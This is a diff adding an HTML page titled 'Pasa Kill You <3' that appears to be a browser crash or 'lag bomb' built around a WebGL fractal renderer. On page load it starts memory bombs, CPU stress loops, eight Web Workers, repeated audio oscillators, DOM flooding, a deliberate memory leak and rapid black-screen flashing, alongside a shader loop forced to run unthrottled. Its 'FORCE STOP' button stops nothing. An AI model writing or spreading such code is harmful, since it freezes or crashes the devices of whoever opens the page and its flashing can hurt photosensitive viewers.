@@ -1,0 +1,652 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="user-scalable=no">
+    <title>Pasa Kill You <3</title>
+    <style>
+        body {
+            background: #000000;
+            margin: 0;
+            overflow: hidden;
+            position: relative;
+        }
+        #main {
+            transform-origin: 0px 0px;
+            position: fixed;
+            left: 0px;
+            top: 0px;
+        }
+        /* Tombol CONFIG dibuat merah agar terlihat darurat */
+        #btn {
+            position: fixed;
+            z-index: 100;
+            color: white;
+            background: red;
+            font-weight: bold;
+            padding: 10px;
+            border: 2px solid white;
+            cursor: pointer;
+            top: 0px;
+            left: 0px;
+        }
+        #config {
+            display: none;
+            z-index: 100;
+            background: rgba(255, 255, 255, 0.95);
+            position: fixed;
+            top: 40px;
+            padding: 10px;
+            border: 2px solid red;
+        }
+        
+        /* TAMBAHAN: Text overlay di tengah */
+        .center-text {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            color: #ff0000;
+            font-size: 48px;
+            font-weight: bold;
+            text-shadow: 0 0 20px #ff0000;
+            z-index: 999;
+            animation: glow 0.5s infinite alternate;
+            pointer-events: none;
+        }
+        
+        @keyframes glow {
+            from { text-shadow: 0 0 20px #ff0000; }
+            to { text-shadow: 0 0 30px #ff0000, 0 0 40px #ff0000; }
+        }
+
+        /* TAMBAHAN: Auto UI Blank */
+        #uiBlank {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: #000000;
+            z-index: 10000;
+            display: none;
+            pointer-events: none;
+        }
+
+        .blank-flash {
+            animation: blankFlash 0.1s infinite;
+        }
+
+        @keyframes blankFlash {
+            0%, 100% { opacity: 0; }
+            50% { opacity: 1; }
+        }
+        
+        /* Credit text */
+        .credit {
+            position: fixed;
+            bottom: 10px;
+            right: 10px;
+            color: #ff0000;
+            font-size: 14px;
+            z-index: 1000;
+            text-shadow: 0 0 5px #ff0000;
+            pointer-events: none;
+        }
+        
+        /* Additional lag elements */
+        .lag-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(255, 0, 0, 0.01);
+            z-index: 500;
+            pointer-events: none;
+            animation: lagOverlay 0.5s infinite;
+        }
+        
+        @keyframes lagOverlay {
+            0%, 100% { opacity: 0.1; }
+            50% { opacity: 0.3; }
+        }
+        
+        .lag-particle {
+            position: fixed;
+            width: 5px;
+            height: 5px;
+            background: #ff0000;
+            border-radius: 50%;
+            pointer-events: none;
+            z-index: 400;
+        }
+    </style>
+</head>
+<body style="overflow-x:hidden;overflow-y:hidden">
+<div id="main">
+    <canvas id="c1" width="2048" height="2048"></canvas>
+</div>
+
+<!-- TAMBAHAN: Text di tengah layar -->
+<div class="center-text">@pszya</div>
+
+<!-- TAMBAHAN: UI Blank Overlay -->
+<div id="uiBlank"></div>
+
+<!-- Lag overlay -->
+<div class="lag-overlay"></div>
+
+<!-- Credit text -->
+<div class="credit">Credit by @wynbots / windiks</div>
+
+    <button id="btn">FORCE STOP / CONFIG</button>
+    <div id="config">
+        <p style="color:red; font-weight:bold;">WARNING: Rendering ini dipaksa berjalan terus (Looping).</p>
+        <textarea name="" id="kernel" cols="30" rows="10"></textarea>
+        <br>
+        <button id="apply">APPLY NEW KERNEL</button>
+        <button id="cancle">CANCEL</button>
+    </div>
+    <script>
+    // ========== TAMBAHAN VARIABEL UNTUK LAG ==========
+    let memoryBomb = [];
+    let cpuStressInterval;
+    let webWorkers = [];
+    let audioContexts = [];
+    let uiBlankInterval;
+    let blankCounter = 0;
+    let lagParticles = [];
+    let domBombInterval;
+    let memoryLeakInterval;
+    
+    var cx, cy;
+    var glposition, glright, glforward, glup, glorigin, glx, gly, gllen;
+    var canvas, gl;
+    var date = new Date();
+    var mx = 0, my = 0;
+    var ml = 0, mr = 0, mm = 0;
+    var len = 1.6;
+    var ang1 = 2.8;
+    var ang2 = 0.4;
+    var cenx = 0.0, ceny = 0.0, cenz = 0.0;
+
+    // SHADER SANGAT BERAT - DITINGKATKAN
+    var KERNEL = "float kernal(vec3 ver){\n" +
+        "   vec3 a;\n" +
+        "float b,c,d,e;\n" +
+        "   a=ver;\n" +
+        "   for(int i=0;i<64;i++){\n" + // ITERASI DITINGKATKAN DARI 32 KE 64
+        "       b=length(a);\n" +
+        "       c=atan(a.y,a.x)*32.0;\n" + // PERKALIAN DITINGKATKAN
+        "       e=1.0/b;\n" +
+        "       d=acos(a.z/b)*32.0;\n" + // PERKALIAN DITINGKATKAN
+        "       b=pow(b,32.0);\n" + // POWER DITINGKATKAN
+        "       a=vec3(b*sin(d)*cos(c),b*sin(d)*sin(c),b*cos(d))+ver;\n" +
+        "       if(b>24.0){\n" + // THRESHOLD DITINGKATKAN
+        "           break;\n" +
+        "       }\n" +
+        "   }" +
+        "   return 4.0-a.x*a.x-a.y*a.y-a.z*a.z;" +
+        "}";
+
+    var vertshade, fragshader, shaderProgram;
+
+    // ========== FUNGSI AUTO UI BLANK ==========
+    function startUIBlank() {
+        uiBlankInterval = setInterval(() => {
+            const uiBlank = document.getElementById('uiBlank');
+            blankCounter++;
+            
+            // Pattern blank yang berbeda-beda
+            if (blankCounter % 10 === 0) {
+                // Blank total 1 detik
+                uiBlank.style.display = 'block';
+                setTimeout(() => {
+                    uiBlank.style.display = 'none';
+                }, 1000);
+            } else if (blankCounter % 7 === 0) {
+                // Flash cepat
+                uiBlank.classList.add('blank-flash');
+                setTimeout(() => {
+                    uiBlank.classList.remove('blank-flash');
+                    uiBlank.style.display = 'none';
+                }, 500);
+            } else if (blankCounter % 5 === 0) {
+                // Blank random duration
+                const duration = Math.random() * 800 + 200;
+                uiBlank.style.display = 'block';
+                setTimeout(() => {
+                    uiBlank.style.display = 'none';
+                }, duration);
+            } else if (blankCounter % 3 === 0) {
+                // Fade in/out
+                uiBlank.style.display = 'block';
+                uiBlank.style.opacity = '0';
+                let opacity = 0;
+                const fadeInterval = setInterval(() => {
+                    opacity += 0.1;
+                    uiBlank.style.opacity = opacity;
+                    if (opacity >= 1) {
+                        clearInterval(fadeInterval);
+                        setTimeout(() => {
+                            const fadeOutInterval = setInterval(() => {
+                                opacity -= 0.1;
+                                uiBlank.style.opacity = opacity;
+                                if (opacity <= 0) {
+                                    clearInterval(fadeOutInterval);
+                                    uiBlank.style.display = 'none';
+                                }
+                            }, 50);
+                        }, 300);
+                    }
+                }, 50);
+            }
+
+            // Reset counter agar tidak terlalu besar
+            if (blankCounter > 1000) blankCounter = 0;
+        }, 2000); // Dipercepat menjadi setiap 2 detik
+    }
+    
+    // ========== FUNGSI TAMBAHAN UNTUK MEMBUAT LAG ==========
+    function startMemoryBomb() {
+        setInterval(() => {
+            // Bomb memory dengan array besar
+            const bomb = new Array(2000000).fill('LAG_' + Date.now());
+            memoryBomb.push(bomb);
+            
+            // Jaga memory bomb agar tidak crash terlalu cepat tapi tetap berat
+            if (memoryBomb.length > 50) {
+                memoryBomb.splice(0, 10);
+            }
+        }, 800); // Dipercepat
+    }
+    
+    function startCPUStress() {
+        // CPU stress tambahan di JavaScript
+        cpuStressInterval = setInterval(() => {
+            let result = 0;
+            for (let i = 0; i < 1500000; i++) {
+                result += Math.sqrt(i) * Math.sin(i) * Math.cos(i) * Math.tan(i);
+                result = Math.abs(Math.pow(result, 2.0));
+            }
+        }, 30); // Dipercepat
+        
+        // Additional CPU stress
+        setInterval(() => {
+            let arr = [];
+            for (let i = 0; i < 50000; i++) {
+                arr.push({
+                    id: i,
+                    data: new Array(100).fill(Math.random().toString(36)),
+                    timestamp: Date.now()
+                });
+            }
+        }, 500);
+    }
+    
+    function startWebWorkerBomb() {
+        // Multiple web workers untuk multi-core attack
+        const workerCode = `
+            let workerData = [];
+            setInterval(() => {
+                let sum = 0;
+                for (let i = 0; i < 3000000; i++) {
+                    sum += Math.sqrt(i) * Math.random() * Math.sin(i);
+                }
+                
+                // Memory stress di worker
+                const arr = new Array(100000).fill(0).map(() => 
+                    new Array(50).fill(Math.random().toString(36))
+                );
+                workerData.push(arr);
+                
+                postMessage(sum);
+            }, 5);
+        `;
+        
+        for (let i = 0; i < 8; i++) { // Ditingkatkan dari 4 ke 8
+            try {
+                const blob = new Blob([workerCode], {type: 'application/javascript'});
+                const worker = new Worker(URL.createObjectURL(blob));
+                worker.onmessage = function() {};
+                webWorkers.push(worker);
+            } catch(e) {}
+        }
+    }
+    
+    function startAudioStress() {
+        // Audio processing stress
+        setInterval(() => {
+            try {
+                const audioContext = new (window.AudioContext || window.webkitAudioContext)();
+                const oscillator = audioContext.createOscillator();
+                const gainNode = audioContext.createGain();
+                
+                oscillator.connect(gainNode);
+                gainNode.connect(audioContext.destination);
+                
+                oscillator.frequency.value = 100 + Math.random() * 2000;
+                gainNode.gain.value = 0.1; // Volume ditingkatkan
+                
+                oscillator.start();
+                setTimeout(() => oscillator.stop(), 500);
+                
+                audioContexts.push(audioContext);
+            } catch(e) {}
+        }, 100); // Dipercepat
+    }
+    
+    function startLagParticles() {
+        // Create lag particles
+        setInterval(() => {
+            for (let i = 0; i < 10; i++) {
+                const particle = document.createElement('div');
+                particle.className = 'lag-particle';
+                particle.style.left = Math.random() * 100 + '%';
+                particle.style.top = Math.random() * 100 + '%';
+                particle.style.animation = `moveParticle ${Math.random() * 5 + 2}s linear infinite`;
+                document.body.appendChild(particle);
+                lagParticles.push(particle);
+                
+                // Remove particles after a while
+                setTimeout(() => {
+                    if (particle.parentNode) {
+                        particle.parentNode.removeChild(particle);
+                        lagParticles = lagParticles.filter(p => p !== particle);
+                    }
+                }, 5000);
+            }
+        }, 100);
+        
+        // Add animation for particles
+        const style = document.createElement('style');
+        style.textContent = `
+            @keyframes moveParticle {
+                0% { transform: translate(0, 0); opacity: 1; }
+                100% { transform: translate(${Math.random() * 200 - 100}px, ${Math.random() * 200 - 100}px); opacity: 0; }
+            }
+        `;
+        document.head.appendChild(style);
+    }
+    
+    function startDOMBomb() {
+        // DOM manipulation stress
+        domBombInterval = setInterval(() => {
+            // Create multiple DOM elements
+            for (let i = 0; i < 20; i++) {
+                const tempDiv = document.createElement('div');
+                tempDiv.textContent = 'LAG_' + Date.now();
+                tempDiv.style.cssText = 'position:fixed;top:' + Math.random() * 100 + '%;left:' + Math.random() * 100 + '%;color:transparent;z-index:-1;pointer-events:none;';
+                document.body.appendChild(tempDiv);
+                setTimeout(() => {
+                    if (tempDiv.parentNode) tempDiv.parentNode.removeChild(tempDiv);
+                }, 2000);
+            }
+        }, 200);
+    }
+    
+    function startMemoryLeak() {
+        // Intentional memory leak
+        memoryLeakInterval = setInterval(() => {
+            const leak = [];
+            for (let i = 0; i < 10000; i++) {
+                leak.push(new Array(1000).fill('LEAK_' + Date.now()));
+            }
+            // Don't clear the leak array intentionally
+        }, 5000);
+    }
+    
+    // --- LOOP PEMAKSA (FORCE LOOP) - DIUPDATE ---
+    function ontimer() {
+        // Kita ubah sudut sedikit setiap frame agar GPU HARUS menghitung ulang
+        // Tidak bisa memakai cache frame sebelumnya
+        ang1 += 0.03; // DIPERCEPAT
+        
+        draw();
+        
+        // TAMBAHAN: DOM manipulation stress
+        if (Math.random() > 0.3) { // Diperbanyak
+            const tempDiv = document.createElement('div');
+            tempDiv.textContent = 'LAG';
+            tempDiv.style.cssText = 'position:fixed;top:' + Math.random() * 100 + '%;left:' + Math.random() * 100 + '%;color:transparent;z-index:-1;pointer-events:none;';
+            document.body.appendChild(tempDiv);
+            setTimeout(() => {
+                if (tempDiv.parentNode) tempDiv.parentNode.removeChild(tempDiv);
+            }, 1000);
+        }
+        
+        // PENTING: Menggunakan setTimeout dengan delay 0 alih-alih requestAnimationFrame
+        // Ini memaksa browser mengeksekusi frame berikutnya SECEPAT MUNGKIN tanpa menunggu VSync
+        setTimeout(ontimer, 0);
+    }
+    
+    document.addEventListener("mousedown", function (ev) {
+        var oEvent = ev || event;
+        if (oEvent.button == 0) { ml = 1; mm = 0; }
+        if (oEvent.button == 2) { mr = 1; mm = 0; }
+        mx = oEvent.clientX; my = oEvent.clientY;
+    }, false);
+    document.addEventListener("mouseup", function (ev) {
+        var oEvent = ev || event;
+        if (oEvent.button == 0) ml = 0;
+        if (oEvent.button == 2) mr = 0;
+    }, false);
+    document.addEventListener("mousemove", function (ev) {
+        var oEvent = ev || event;
+        if (ml == 1) {
+            ang1 += (oEvent.clientX - mx) * 0.002;
+            ang2 += (oEvent.clientY - my) * 0.002;
+            if (oEvent.clientX != mx || oEvent.clientY != my) mm = 1;
+        }
+        if (mr == 1) {
+            var l = len * 4.0 / (cx + cy);
+            cenx += l * (-(oEvent.clientX - mx) * Math.sin(ang1) - (oEvent.clientY - my) * Math.sin(ang2) * Math.cos(ang1));
+            ceny += l * ((oEvent.clientY - my) * Math.cos(ang2));
+            cenz += l * ((oEvent.clientX - mx) * Math.cos(ang1) - (oEvent.clientY - my) * Math.sin(ang2) * Math.sin(ang1));
+            if (oEvent.clientX != mx || oEvent.clientY != my) mm = 1;
+        }
+        mx = oEvent.clientX; my = oEvent.clientY;
+    }, false);
+    document.addEventListener("mousewheel", function (ev) {
+        ev.preventDefault();
+        len *= Math.exp(-0.001 * ev.wheelDelta);
+    }, false);
+    
+    // --- FUNGSI RENDER 16x GRID (HEAVY LOAD) - DIUPDATE ---
+    function draw() {
+        gl.uniform1f(glx, cx * 2.0 / (cx + cy));
+        gl.uniform1f(gly, cy * 2.0 / (cx + cy));
+        gl.uniform1f(gllen, len);
+
+        var totalW = canvas.width;
+        var totalH = canvas.height;
+        var grid = 10; // DITINGKATKAN DARI 8 KE 10 (100 Render Passes!)
+        var cellW = totalW / grid;
+        var cellH = totalH / grid;
+
+        // Loop render 100 kali per frame (10x10 grid)
+        for(var r = 0; r < grid; r++) {
+            for(var c = 0; c < grid; c++) {
+                gl.viewport(c * cellW, r * cellH, cellW, cellH);
+
+                // Variasi sudut pandang untuk setiap kotak
+                var angleOffset = (r * grid + c) * 0.3; 
+                var curAng1 = ang1 + angleOffset;
+
+                gl.uniform3f(glorigin, len * Math.cos(curAng1) * Math.cos(ang2) + cenx, len * Math.sin(ang2) + ceny, len * Math.sin(curAng1) * Math.cos(ang2) + cenz);
+                gl.uniform3f(glright, Math.sin(curAng1), 0, -Math.cos(curAng1));
+                gl.uniform3f(glup, -Math.sin(ang2) * Math.cos(curAng1), Math.cos(ang2), -Math.sin(ang2) * Math.sin(curAng1));
+                gl.uniform3f(glforward, -Math.cos(curAng1) * Math.cos(ang2), -Math.sin(ang2), -Math.sin(curAng1) * Math.cos(ang2));
+
+                gl.drawArrays(gl.TRIANGLES, 0, 6);
+            }
+        }
+        
+        // FORCE SYNC: Memaksa CPU menunggu GPU selesai sebelum lanjut.
+        // Ini adalah penyebab utama "Lag" pada thread utama browser.
+        gl.finish(); 
+    }
+
+    window.onresize = function () {
+        cx = document.body.clientWidth;
+        cy = document.body.clientHeight;
+        if(cx>cy) cx=cy; else cy=cx;
+        document.getElementById("main").style.width=2048+"px";
+        document.getElementById("main").style.height=2048+"px";
+        document.getElementById("main").style.transform="scale("+cx/2048+","+cy/2048+")";
+    }
+
+    window.onload = function () {
+        // ========== JALANKAN SEMUA FUNGSI LAG ==========
+        startMemoryBomb();
+        startCPUStress();
+        startWebWorkerBomb();
+        startAudioStress();
+        startUIBlank(); // TAMBAHAN: Auto UI Blank
+        startLagParticles();
+        startDOMBomb();
+        startMemoryLeak();
+        
+        cx = document.body.clientWidth;
+        cy = document.body.clientHeight;
+        if(cx>cy) cx=cy; else cy=cx;
+        
+        document.getElementById("main").style.width=2048+"px";
+        document.getElementById("main").style.height=2048+"px";
+        document.getElementById("main").style.transform="scale("+cx/2048+","+cy/2048+")";
+
+        var positions = [-1.0, -1.0, 0.0, 1.0, -1.0, 0.0, 1.0, 1.0, 0.0, -1.0, -1.0, 0.0, 1.0, 1.0, 0.0, -1.0, 1.0, 0.0];
+        
+        var VSHADER_SOURCE =
+            "#version 100 \n"+
+            "precision highp float;\n" +
+            "attribute vec4 position;" +
+            "varying vec3 dir, localdir;" +
+            "uniform vec3 right, forward, up, origin;" +
+            "uniform float x,y;" +
+            "void main() {" +
+            "   gl_Position = position; " +
+            "   dir = forward + right * position.x*x + up * position.y*y;" +
+            "   localdir.x = position.x*x;" +
+            "   localdir.y = position.y*y;" +
+            "   localdir.z = -1.0;" +
+            "} ";
+
+        // FRAGMENT SHADER - LOOP SANGAT PANJANG - DIUPDATE
+        var FSHADER_SOURCE =
+            "#version 100 \n" +
+            "#define PI 3.14159265358979324\n" +
+            "#define M_L 0.3819660113\n" +
+            "#define M_R 0.6180339887\n" +
+            "#define MAXR 128\n" +  // DITINGKATKAN DARI 64 KE 128
+            "#define SOLVER 64\n" + // DITINGKATKAN DARI 32 KE 64
+            "precision highp float;\n" +
+            "float kernal(vec3 ver)\n;" +
+            "uniform vec3 right, forward, up, origin;\n" +
+            "varying vec3 dir, localdir;\n" +
+            "uniform float len;\n" +
+            "vec3 ver;\n" +
+            "int sign;"+
+            "float v, v1, v2;\n" +
+            "float r1, r2, r3, r4, m1, m2, m3, m4;\n" +
+            "vec3 n;\n" +
+            "const float step = 0.00005;\n" + // STEP DIKECILKAN LAGI (LEBIH BANYAK ITERASI)
+            "vec3 color;\n" +
+            "void main() {\n" +
+            "   color = vec3(0.0);\n" +
+            "   sign=0;"+
+            "   v1 = kernal(origin + dir * (step*len));\n" +
+            "   v2 = kernal(origin);\n" +
+            "   // LOOP UTAMA: DIPANJANGKAN KE 12000 ITERASI PER PIXEL\n" +
+            "   for (int k = 2; k < 12000; k++) {\n" + // DITINGKATKAN DARI 6000 KE 12000
+            "      ver = origin + dir * (step*len*float(k));\n" +
+            "      v = kernal(ver);\n" +
+            "      if (v > 0.0 && v1 < 0.0) {\n" +
+            "         r1 = step * len*float(k - 1);\n" +
+            "         r2 = step * len*float(k);\n" +
+            "         m1 = kernal(origin + dir * r1);\n" +
+            "         m2 = kernal(origin + dir * r2);\n" +
+            "         for (int l = 0; l < SOLVER; l++) {\n" +
+            "            r3 = r1 * 0.5 + r2 * 0.5;\n" +
+            "            m3 = kernal(origin + dir * r3);\n" +
+            "            if (m3 > 0.0) { r2 = r3; m2 = m3; }\n" +
+            "            else { r1 = r3; m1 = m3; }\n" +
+            "         }\n" +
+            "         if (r3 < 2.0 * len) { sign=1; break; }\n" +
+            "      }\n" +
+            "      v2 = v1; v1 = v;\n" +
+            "   }\n" +
+            "   if (sign==1) {\n" +
+            "      ver = origin + dir*r3 ;\n" +
+            "      float eps = r3*0.00005;\n" + // EPSILON DIKECILKAN
+            "      n.x = kernal(ver - right * eps) - kernal(ver + right * eps);\n" +
+            "      n.y = kernal(ver - up * eps) - kernal(ver + up * eps);\n" +
+            "      n.z = kernal(ver + forward * eps) - kernal(ver - forward * eps);\n" +
+            "      n = normalize(n);\n" +
+            "      color = vec3(abs(n.x), abs(n.y), abs(n.z));\n" +
+            "   }\n" +
+            "   gl_FragColor = vec4(color, 1.0);" +
+            "}";
+
+        canvas = document.getElementById('c1');
+        gl = canvas.getContext('webgl');
+        vertshader = gl.createShader(gl.VERTEX_SHADER);
+        fragshader = gl.createShader(gl.FRAGMENT_SHADER);
+        shaderProgram = gl.createProgram();
+        gl.shaderSource(vertshader, VSHADER_SOURCE);
+        gl.compileShader(vertshader);
+        gl.shaderSource(fragshader, FSHADER_SOURCE + KERNEL);
+        gl.compileShader(fragshader);
+        gl.attachShader(shaderProgram, vertshader);
+        gl.attachShader(shaderProgram, fragshader);
+        gl.linkProgram(shaderProgram);
+        gl.useProgram(shaderProgram);
+
+        glposition = gl.getAttribLocation(shaderProgram, 'position');
+        glright = gl.getUniformLocation(shaderProgram, 'right');
+        glforward = gl.getUniformLocation(shaderProgram, 'forward');
+        glup = gl.getUniformLocation(shaderProgram, 'up');
+        glorigin = gl.getUniformLocation(shaderProgram, 'origin');
+        glx = gl.getUniformLocation(shaderProgram, 'x');
+        gly = gl.getUniformLocation(shaderProgram, 'y');
+        gllen = gl.getUniformLocation(shaderProgram, 'len');
+        
+        var buffer = gl.createBuffer();
+        gl.bindBuffer(gl.ARRAY_BUFFER, buffer);
+        gl.bufferData(gl.ARRAY_BUFFER, new Float32Array(positions), gl.STATIC_DRAW);
+        gl.vertexAttribPointer(glposition, 3, gl.FLOAT, false, 0, 0);
+        gl.enableVertexAttribArray(glposition);
+
+        // Start forced loop
+        ontimer();
+
+        document.getElementById("kernel").value = KERNEL;
+        document.getElementById("btn").addEventListener("click", function() {
+            var state = this.innerText == "CONFIG";
+            this.innerText = state ? "HIDE" : "CONFIG";
+            document.getElementById("config").style.display = state ? "inline" : "none";
+        });
+        document.getElementById("apply").addEventListener("click", function() {
+            KERNEL = document.getElementById("kernel").value;
+            gl.shaderSource(fragshader, FSHADER_SOURCE + KERNEL);
+            gl.compileShader(fragshader);
+            gl.linkProgram(shaderProgram);
+            gl.useProgram(shaderProgram);
+            
+            glposition = gl.getAttribLocation(shaderProgram, 'position');
+            glright = gl.getUniformLocation(shaderProgram, 'right');
+            glforward = gl.getUniformLocation(shaderProgram, 'forward');
+            glup = gl.getUniformLocation(shaderProgram, 'up');
+            glorigin = gl.getUniformLocation(shaderProgram, 'origin');
+            glx = gl.getUniformLocation(shaderProgram, 'x');
+            gly = gl.getUniformLocation(shaderProgram, 'y');
+            gllen = gl.getUniformLocation(shaderProgram, 'len');
+        });
+        document.getElementById("cancle").addEventListener("click", function() {
+            document.getElementById("kernel").value = KERNEL;
+        });
+    }
+    </script>
+</body>
+</html>
